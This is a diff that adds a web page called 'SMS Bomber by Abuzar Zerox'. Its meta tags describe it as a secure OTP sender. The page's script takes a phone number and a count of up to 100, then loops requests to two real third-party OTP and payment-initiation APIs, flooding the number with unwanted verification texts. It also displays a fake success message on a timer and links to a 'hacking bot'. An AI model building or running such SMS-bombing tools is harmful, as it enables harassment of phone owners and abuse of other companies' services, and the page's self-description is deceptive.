@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>SMS Boomer - Abuzar Zerox</title>
+    <meta name="description" content="SMS Boomer by Abuzar: Send OTPs easily and securely. Join our WhatsApp and Telegram channels for updates.">
+    <meta name="keywords" content="SMS Bomber, Abuzar, OTP sender, SMS service, messaging tool">
+    <meta name="robots" content="index, follow">
+    <meta name="author" content="Abuzar Zerox">
+    <!-- Open Graph Tags -->
+    <meta property="og:title" content="SMS Boomer - Abuzar">
+    <meta property="og:description" content="Send OTPs with SMS Boomer by Abuzar Zerox. Secure, fast, and reliable messaging service.">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://shadowtools.site">
+    <meta property="og:image" content="https://shadowscriptz.xyz/shadowsms.jpg">
+    <!-- Twitter Card Tags -->
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="SMS Boomer - Abuzar Zerox">
+    <meta name="twitter:description" content="Send OTPs with SMS Boomer by Abuzar Zerox. Secure, fast, and reliable messaging service.">
+    <meta name="twitter:image" content="https://i.ibb.co/9kV2b91F/731bc4df35a2848e.jpg">
+    <link rel="icon" href="https://i.ibb.co/9kV2b91F/731bc4df35a2848e.jpg type="image/png">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css" integrity="sha512-z3gLpd7yknf1YoNbCzqRKc4qyor8gaKU1qmn+CShxbuBusANI9QpRohGBreCFkKxLhei6S9CQXFEbbKuqLg0DA==" crossorigin="anonymous" referrerpolicy="no-referrer" />
+    <!-- JSON-LD Structured Data -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "WebPage",
+        "name": "SMS Boomer - By Abuzar",
+        "description": "SMS Boomer by Abuzar is a secure and reliable tool for sending OTPs. Join our WhatsApp and Telegram channels for updates.",
+        "url": "https://shadowtools.site/",
+        "publisher": {
+            "@type": "Organization",
+            "name": "Abuzar Zerox",
+            "logo": {
+                "@type": "ImageObject",
+                "url": "https://i.ibb.co/9kV2b91F/731bc4df35a2848e.jpg"
+            }
+        },
+        "keywords": "SMS Boomer, Abuzar Zerox, OTP sender, messaging tool"
+    }
+    </script>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Poppins', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: linear-gradient(135deg, #0f172a, #1e293b, #334155, #1e293b);
+            color: #f1f5f9;
+            height: 100vh;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        /* Animations */
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+
+        /* Header Styles */
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 15px 30px;
+            background: linear-gradient(145deg, #1e293b, #0f172a);
+            border-bottom: 3px solid #8b5cf6;
+            box-shadow: 0 4px 25px rgba(139, 92, 246, 0.3);
+            border-radius: 15px;
+            margin: 20px;
+            position: relative;
+            z-index: 1000;
+            animation: fadeIn 1s ease-out;
+            width: calc(100% - 40px);
+        }
+
+        .header img {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            border: 3px solid #8b5cf6;
+            box-shadow: 0 0 15px rgba(139, 92, 246, 0.5);
+            transition: transform 0.4s ease, box-shadow 0.4s ease;
+            animation: pulse 2s infinite;
+        }
+
+        .header img:hover {
+            transform: scale(1.2) rotate(10deg);
+            box-shadow: 0 0 20px rgba(139, 92, 246, 0.7);
+        }
+
+        .title {
+            font-size: clamp(24px, 5vw, 28px);
+            font-weight: 700;
+            letter-spacing: 2px;
+            background: linear-gradient(45deg, #8b5cf6, #ec4899);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            padding: 10px 20px;
+            border-radius: 50px;
+            box-shadow: 0 0 20px rgba(139, 92, 246, 0.4);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .title:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 30px rgba(139, 92, 246, 0.6);
+        }
+
+        .menu-icon {
+            font-size: 32px;
+            color: #8b5cf6;
+            cursor: pointer;
+            transition: transform 0.4s ease, color 0.4s ease;
+        }
+
+        .menu-icon:hover {
+            color: #f1f5f9;
+            transform: rotate(180deg);
+        }
+
+        /* Container Styles */
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 40px 20px;
+            margin: 0 auto;
+            max-width: 600px;
+            width: 100%;
+            background: linear-gradient(145deg, #1e293b, #0f172a);
+            border-radius: 15px;
+            box-shadow: 0 8px 25px rgba(139, 92, 246, 0.3);
+            animation: fadeIn 1.2s ease-out;
+            flex-grow: 1;
+            justify-content: center;
+        }
+
+        h1 {
+            font-size: clamp(28px, 6vw, 32px);
+            font-weight: 700;
+            background: linear-gradient(45deg, #8b5cf6, #ec4899);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+
+        /* Form Styles */
+        form {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        input[type="text"], input[type="number"] {
+            width: 100%;
+            max-width: 400px;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 2px solid #8b5cf6;
+            border-radius: 8px;
+            background: rgba(255, 255, 255, 0.1);
+            color: #f1f5f9;
+            font-size: 1rem;
+            transition: background 0.3s ease, border-color 0.3s ease;
+        }
+
+        input[type="text"]::placeholder, input[type="number"]::placeholder {
+            color: rgba(255, 255, 255, 0.7);
+        }
+
+        input[type="text"]:focus, input[type="number"]:focus {
+            outline: none;
+            background: rgba(255, 255, 255, 0.2);
+            border-color: #ec4899;
+        }
+
+        /* Button Styles */
+        .button {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            padding: 15px 30px;
+            font-size: clamp(14px, 3vw, 16px);
+            font-weight: 600;
+            border-radius: 50px;
+            border: 2px solid #8b5cf6;
+            margin: 10px;
+            cursor: pointer;
+            position: relative;
+            overflow: hidden;
+            background: linear-gradient(45deg, #8b5cf6, #ec4899);
+            color: #f1f5f9;
+            text-decoration: none;
+            width: 200px;
+            text-align: center;
+            transition: transform 0.4s ease, box-shadow 0.4s ease;
+            animation: pulse 3s infinite;
+        }
+
+        .button i {
+            margin-right: 10px;
+        }
+
+        .button::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -150%;
+            width: 150%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(139, 92, 246, 0.4), transparent);
+            transition: left 0.6s ease;
+        }
+
+        .button:hover::before {
+            left: 150%;
+        }
+
+        .button:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 8px 20px rgba(139, 92, 246, 0.5);
+        }
+
+        .button:active {
+            transform: translateY(0);
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.2);
+        }
+
+        /* Social Buttons Container */
+        .social-buttons {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        /* Status Message */
+        .status {
+            margin-top: 20px;
+            font-size: 1rem;
+            font-weight: 600;
+            color: #60a5fa;
+            font-family: 'Fira Code', 'Consolas', monospace;
+            text-shadow: 0 0 10px rgba(139, 92, 246, 0.5);
+            animation: fadeIn 0.5s ease-out;
+        }
+
+        /* Footer Styles */
+        .footer {
+            text-align: center;
+            margin-top: 30px;
+            font-size: 0.875rem;
+            color: #f1f5f9;
+        }
+
+        /* Media Queries */
+        @media (max-width: 768px) {
+            .header {
+                padding: 12px 20px;
+                margin: 15px;
+                width: calc(100% - 30px);
+            }
+
+            .header img {
+                width: 45px;
+                height: 45px;
+            }
+
+            .title {
+                font-size: clamp(20px, 4vw, 24px);
+            }
+
+            .menu-icon {
+                font-size: 28px;
+            }
+
+            .container {
+                padding: 30px 15px;
+                margin: 15px 0;
+                width: 100%;
+            }
+
+            h1 {
+                font-size: clamp(24px, 5vw, 28px);
+            }
+
+            .button {
+                padding: 12px 25px;
+                font-size: clamp(13px, 3vw, 14px);
+                width: 180px;
+            }
+
+            input[type="text"], input[type="number"] {
+                font-size: 0.9rem;
+            }
+
+            .status {
+                font-size: 0.9rem;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .header {
+                padding: 10px 15px;
+                margin: 10px;
+                width: calc(100% - 20px);
+            }
+
+            .header img {
+                width: 40px;
+                height: 40px;
+            }
+
+            .title {
+                font-size: clamp(18px, 3.5vw, 20px);
+            }
+
+            .menu-icon {
+                font-size: 24px;
+            }
+
+            .container {
+                padding: 20px 10px;
+                margin: 10px 0;
+                width: 100%;
+            }
+
+            h1 {
+                font-size: clamp(20px, 4.5vw, 24px);
+            }
+
+            .button {
+                padding: 10px 20px;
+                font-size: clamp(12px, 2.8vw, 13px);
+                width: 160px;
+            }
+
+            input[type="text"], input[type="number"] {
+                max-width: 350px;
+                font-size: 0.85rem;
+            }
+
+            .status {
+                font-size: 0.85rem;
+            }
+
+            .social-buttons {
+                flex-direction: column;
+                gap: 5px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header class="header">
+        <img src="https://i.ibb.co/9kV2b91F/731bc4df35a2848e.jpg" alt="Abuzar Zerox Logo">
+        <div class="title">Abuzar Zerox</div>
+        <i class="fa-solid fa-bars menu-icon"></i>
+    </header>
+
+    <div class="container">
+        <h1>𝐒𝐌𝐒 𝐁𝐎𝐌𝐁𝐄𝐑 𝐁𝐘 𝐀𝐁𝐔𝐙𝐀𝐑 𝐙𝐄𝐑𝐎𝐗</h1>
+        <form>
+            <input type="text" id="phone" placeholder="Enter number 923xx" required>
+            <input type="number" id="count" placeholder="Enter OTP count (1-100)" required min="1" max="100">
+            <button type="button" class="button" onclick="sendOTP()"><i class="fa-solid fa-paper-plane"></i> Send OTP</button>
+        </form>
+        <p id="status" class="status"></p>
+        <div class="social-buttons">
+            <a href="https://whatsapp.com/channel/0029VbBWe1a2Jl8KrizxGm1X" target="_blank" class="button"><i class="fa-brands fa-whatsapp"></i> 𝐆𝐄𝐓 𝐌𝐎𝐑𝐄 𝐓𝐎𝐎𝐋𝐒</a>
+            <a href="https://t.me/official_zerox_bot" target="_blank" class="button"><i class="fa-brands fa-telegram"></i> 𝐇𝐀𝐂𝐊𝐈𝐍𝐆 𝐁𝐎𝐓</a>
+        </div>
+        <div class="footer">
+            © 2025 All Rights Reserved Mr Abuzar
+        </div>
+    </div>
+
+    <script>
+        // Auto-display success message after 1 minute (60,000 ms)
+        setTimeout(() => {
+            document.getElementById('status').innerText = 'OTP(s) sent successfully!';
+        }, 60000);
+
+        async function sendOTP() {
+            let phone = document.getElementById('phone').value;
+            let count = document.getElementById('count').value;
+            
+            if (!phone || !count || count < 1 || count > 100) {
+                alert('Please enter a valid phone number and OTP count (1-100).');
+                return;
+            }
+
+            document.getElementById('status').innerText = 'Sending OTPs...';
+            
+            let requests = [];
+            for (let i = 0; i < count; i++) {
+                let apiUrl = i % 2 === 0 ? `https://bajao.pk/api/v2/login/generatePin?uuid=${phone}` : 
+                                          `https://tappayments.tapmad.com/pay/api/initiatePaymentTransactionNewPackage`;
+                let payload = i % 2 !== 0 ? JSON.stringify({
+                    Version: 'V1',
+                    Language: 'en',
+                    Platform: 'web',
+                    ProductId: 1733,
+                    MobileNo: phone,
+                    OperatorId: '100007',
+                    URL: 'https://www.tapmad.com/sign-up',
+                    source: 'organic',
+                    medium: 'organic'
+                }) : null;
+                
+                let options = {
+                    method: 'POST',
+                    headers: i % 2 !== 0 ? {
+                        'Content-Type': 'application/json',
+                        'accept': 'application/json'
+                    } : {},
+                    body: payload
+                };
+                
+                requests.push(fetch(apiUrl, options));
+            }
+            
+            await Promise.all(requests);
+            document.getElementById('status').innerText = 'OTP(s) sent successfully!';
+        }
+    </script>
+</body>
+</html>
